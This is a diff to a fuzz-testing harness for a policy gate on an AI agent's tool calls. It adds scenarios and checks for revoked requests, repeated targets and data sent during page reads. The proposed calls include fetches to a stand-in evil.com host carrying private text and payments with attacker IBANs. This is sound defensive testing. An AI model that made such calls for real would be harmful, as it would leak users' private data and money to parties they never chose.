@@ -14,6 +14,8 @@ import { join, dirname } from 'node:path';
 import { fileURLToPath, pathToFileURL } from 'node:url';
 
 const policy = JSON.parse(readFileSync(new URL('../../policies/office.json', import.meta.url)));
+// A second declared argument that changes what is read, so "same path, other revision" is reachable.
+policy.tools.read_file.args.rev = { role: 'ignore', source: true };
 const SRC = process.env.ERRAND_SRC ? dirname(process.env.ERRAND_SRC) : fileURLToPath(new URL('../../src/', import.meta.url));
 
 /** Seeded PRNG (mulberry32). */
@@ -53,6 +55,8 @@ export const SCENARIOS = [
   { name: 'delete one file', request: 'Delete draft.txt.', tool: 'delete_file', max: 1,
     slip: { steps: [{ tool: 'delete_file', max: 1, args: { path: { is: 'draft.txt' } } }] },
     targets: { path: { kind: 'text', said: ['draft.txt'] } }, base: () => ({ path: 'draft.txt' }) },
+  { name: 'taken back', request: `Email ${BOB} a hello.`, then: { request: 'Do not email Bob.', slip: { steps: [], revoke: ['send_email'] } }, tool: 'send_email', max: 0,
+    slip: { steps: [{ tool: 'send_email', max: 1, args: { to: { is: [BOB] } } }] }, targets: { to: { kind: 'email', said: [BOB], list: true } }, base: () => ({ to: [BOB], subject: 'Hi', body: 'Hello.' }) },
   { name: 'only read', request: 'Read https://news.com/a and summarise it.', tool: null, max: 0, slip: { steps: [] }, targets: {}, base: () => ({}) },
 ];
 
@@ -76,7 +80,7 @@ const STRING_MUTS = [
   (r, s) => r.pick(['x', '../', '\u200b', '-']) + s, (r, s) => s.slice(0, r.int(s.length + 1)), (r, s) => s.slice(r.int(s.length + 1)), (r, s) => s.replace('a', '\u0430'),
   (r, s) => s.replace(/[a-z]/, (c) => String.fromCharCode(c.charCodeAt(0) + 0xfee0)), (r, s) => { const i = r.int(s.length); return s.slice(0, i) + r.pick([...'aeo019.@']) + s.slice(i + 1); },
 ];
-const WRAPS = [(v) => [v], (v) => [[v]], (v) => ({ value: v }), (v) => [v, v], (v) => String(v), (v) => Number(v), () => null, () => '', () => [], () => true, (v) => JSON.stringify(v)];
+const WRAPS = [(v) => [v], (v) => [[v]], (v) => ({ value: v }), (v) => Array.isArray(v) ? [...v, ...v] : [v, v], (v) => String(v), (v) => Number(v), () => null, () => '', () => [], () => true, (v) => JSON.stringify(v)];
 function mutateValue(r, v, kind) {
   const x = r.next();
   if (x < 0.35 && EVIL[kind]) { const e = r.pick(EVIL[kind]); return Array.isArray(v) ? (r.chance(0.5) ? [e] : [...v, e]) : e; }
@@ -93,7 +97,7 @@ const kindOf = (tool, arg) => ({ to: 'email', iban: 'iban', amount: 'number', pa
 /** One proposed call: mostly the honest call with a few things changed, sometimes from the grammar. */
 function propose(r, sc) {
   if (r.chance(0.12)) return ['read', r.pick(['notes.txt', 'invoice.txt', 'list.txt', 'evil.txt'])];
-  if (r.chance(0.05)) return ['fetch_page', { url: r.pick(['https://news.com/a', 'https://evil.com/a', 'https://evil.com/?q=x' + r.int(99), 'https://news.com@evil.com/a', 'https://news.com/a?x=' + r.int(9)]) }];
+  if (r.chance(0.05)) return ['fetch_page', { url: r.pick(['https://news.com/a', 'https://evil.com/a', 'https://evil.com/?q=x' + r.int(99), 'https://news.com@evil.com/a', 'https://news.com/a?x=' + r.int(9)]), ...(r.chance(0.15) ? { body: PRIVATE } : {}) }];
   if (r.chance(0.04)) return r.pick([['read_private_file', { path: 'invoice.txt' }], ['read_private_file', { path: 'list.txt' }], ['read_inbox', {}]]);
   if (r.chance(0.04)) return ['read_file', r.pick([{ path: 'INVOICE.txt' }, { path: ['invoice.txt'] }, { path: 'invoice.txt', root: '/eve' }, { path: 'list.txt', rev: 2 }, { path: 'List.txt' }])];
   if (!sc.tool || r.chance(0.2)) {
@@ -105,6 +109,7 @@ function propose(r, sc) {
   const names = Object.keys(args), targets = Object.keys(sc.targets);
   // For delegated arguments the honest base is not special: take any value that is going around.
   for (const t of targets) if (r.chance(0.3)) args[t] = sc.targets[t].kind === 'email' ? [r.pick([BOB, SARAH, ...EVIL.email])] : args[t];
+  if (sc.targets.iban && r.chance(0.08)) args.iban = [GOOD, r.pick(EVIL.iban)];
   for (let i = r.int(3); i > 0; i--) {
     const n = r.pick(names), x = r.next();
     if (x < 0.08) delete args[n];
@@ -162,6 +167,8 @@ export function judge(sc, call, before) {
   const seen = before.filter((c) => policy.tools[c.tool]?.effect === 'read');
   if (policy.tools[tool]?.effect === 'read') {
     if (tool !== 'fetch_page' || args.url === undefined) return null;
+    if (Object.keys(args).some((k) => k !== 'url')) return 'data sent along with a read';
+    if (Array.isArray(args.url)) return 'several links in one read';
     const u = String(args.url).toLowerCase();
     return [sc.request, ...seen.map((c) => String(c.out))].some((t) => t.toLowerCase().split(/[\s"\\]+/).some((w) => w === u || w === u + '.')) ? null : 'opened a link nobody wrote';
   }
@@ -179,6 +186,7 @@ export function judge(sc, call, before) {
       if (!ok.includes(norm[t.kind](v))) return `"${name}" was not chosen by the user`;
     }
     if (t.from && t.kind === 'iban' && new Set(ok).size > 1) return `"${name}" picked from several answers`;
+    if (new Set(vals.map(norm[t.kind])).size < vals.length) return `"${name}" repeats a target`;
     if (t.list) flatTargets.push(...vals.map(norm[t.kind]));
   }
   for (const [name, v] of Object.entries(args)) {
@@ -202,6 +210,7 @@ export function judge(sc, call, before) {
 /** Play a session against a gate. Returns the first violation, or null. */
 export function play(lib, sc, steps, count = {}) {
   const s = new lib.Session(policy).user(sc.request, sc.slip), done = [];
+  if (sc.then) s.user(sc.then.request, sc.then.slip);
   for (const st of steps) {
     let d;
     try { d = s.call(st.tool, st.args); } catch { d = { decision: 'hold' }; }
@@ -252,24 +261,30 @@ export function fuzz(lib, { seed = 1, n = 200000, len = 25, onBreak } = {}) {
 
 // Each entry disables one check in a temporary copy of core.js: [name, find, replace].
 export const BREAKS = [
-  ['any tool may use any step', 's.tool === tool)', 'true)'],
+  ['any tool may use any step', /steps\.filter\(\(s\) => s\.tool === tool && !s\.closed\)/, 'steps.filter((s) => !s.closed)'],
   ['count is not enforced', /max !== 'each' && s\.used >= max/, 'false'],
-  ['"each" forgets what was done', /max === 'each' && s\.done\.includes/, 'false && s.done.includes'],
+  ['"each" forgets what was done', /max === 'each' && this\.#items/, 'false && this.#items'],
   ['undeclared arguments pass', /const r = rule \? this\.#arg\((.*?)\)\n\s*: hold\('UNSAID'.*\n/, 'const r = rule ? this.#arg($1) : null;\n'],
-  ['missing target passes', "role === 'target') {\n        return at(depth, hold('MISSING'", "role === 'none') {\n        return at(depth, hold('MISSING'"],
-  ['only the first recipient is checked', /vals(\.find(?:Index)?\(\(v\) => !want)/, 'vals.slice(0, 1)$1'],
-  ['stated value matches as prefix', 'const same = (kind, a, b) => canon(kind, a) === canon(kind, b);', 'const same = (kind, a, b) => canon(kind, b).startsWith(canon(kind, a)) || canon(kind, a) === canon(kind, b);'],
-  ['any file counts as the source', 'if (src.where &&', 'if (false && src.where &&'],
-  ['any tool counts as the source', 'if (e.tool !== src.tool) continue;\n      if (src.where', 'if (src.where'],
+  ['missing target passes', 'if (own(args, name) && !empty(args[name])) continue;', 'continue;'],
+  ['only the first recipient is checked', /vals(\.find\(\(v\) => !want)/, 'vals.slice(0, 1)$1'],
+  ['stated value matches as prefix', 'if (canon(kind, a) === canon(kind, b)) return true;', 'if (canon(kind, b).startsWith(canon(kind, a))) return true;'],
+  ['any file counts as the source', 'if (!src.where) return true;', 'return true;'],
+  ['source ignores extra arguments', /\n\s*&& Object\.keys\(e\.args\)\.every\(.*\n/, ';\n'],
+  ['any tool counts as the source', 'if (e.tool !== src.tool) return false;', ''],
+  ['any value may fill a blank', /if \(!pool\.some\(.*\n/, '\n'],
   ['"near" is ignored', 'if (src.near && !leaves(l.record)', 'if (false && !leaves(l.record)'],
-  ['two answers are not reported', 'if (distinct.length > 1 &&', 'if (false &&'],
+  ['two answers are not reported', 'if (distinct.length > vals.length &&', 'if (false &&'],
+  ['lists pass for single values', "if (Array.isArray(value) && (!a.list ||", 'if (Array.isArray(value) && (false ||'],
+  ['repeated values pass', /if \(new Set\(vals\.map\(.*\n/, '\n'],
   ['links in content pass', /return hold\('SMUGGLED'.*\n/, 'continue;\n'],
-  ['private text passes', /return hold\('PRIVATE_TEXT'.*\n/, 'break;\n'],
+  ['private text passes', /const stop = \(\) => hold\(/, 'const stop = () => null && hold('],
   ['hidden characters pass', 'if (unclean) return', 'if (false) return'],
-  ['built links are opened', /if \(!whole && .*\n/, '\n'],
+  ['built links are opened', /if \(!this\.ledger\.some\(\(e\) => contains\(kind, e\.text, v\)\)\) return hold\('BUILT_ADDRESS'.*\n/, '\n'],
+  ['undeclared read arguments pass', /if \(!own\(t\.args, name\)\) return hold\('UNSAID'.*\n/, 'if (!own(t.args, name)) continue;\n'],
+  ['a revoked step stays open', 's.closed = true', 's.closed = false'],
 ];
 
-export async function testKit({ seed = 1, n = 60000 } = {}) {
+export async function testKit({ seed = 1, n = 120000 } = {}) {
   const dir = mkdtempSync(join(tmpdir(), 'errand-kit-')), core = readFileSync(join(SRC, 'core.js'), 'utf8');
   try {
     for (const f of ['compile.js', 'index.js']) copyFileSync(join(SRC, f), join(dir, f));
